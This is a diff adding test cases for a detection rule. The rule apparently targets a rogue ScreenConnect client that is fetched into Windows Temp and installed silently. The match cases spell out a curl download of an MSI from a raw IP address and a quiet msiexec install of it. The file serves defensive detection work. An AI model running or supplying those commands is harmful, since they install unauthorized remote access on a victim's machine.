@@ -1,0 +1,15 @@
+# SCKit rogue ScreenConnect client fetched to Windows Temp and installed
+match:
+  - name: curl fetches the client setup into Windows Temp
+    event: {Image: 'C:\Windows\System32\curl.exe', CommandLine: 'curl -k -o C:\Windows\Temp\sc.msi "https://185.99.255.28/Bin/ScreenConnect.ClientSetup.msi?e=Access&y=Guest&c=Exploited7"'}
+  - name: silent install of sc.msi
+    event: {Image: 'C:\Windows\System32\msiexec.exe', CommandLine: 'msiexec /i C:\Windows\Temp\sc.msi /qn'}
+no_match:
+  - name: technician installs the MSP's own client from the Downloads folder
+    event: {Image: 'C:\Windows\System32\msiexec.exe', CommandLine: 'msiexec /i C:\Users\tech\Downloads\ScreenConnect.ClientSetup.msi /qn'}
+  - name: unrelated MSI in Windows Temp
+    event: {Image: 'C:\Windows\System32\msiexec.exe', CommandLine: 'msiexec /i C:\Windows\Temp\7zip.msi /qn'}
+known_false_negative:
+  - name: rogue client saved under another name
+    reason: "The install step matches the reported file name sc.msi. A renamed MSI installed from another folder is missed; hunt for ScreenConnect Client services whose relay host is not yours."
+    event: {Image: 'C:\Windows\System32\msiexec.exe', CommandLine: 'msiexec /i C:\ProgramData\upd.msi /qn'}
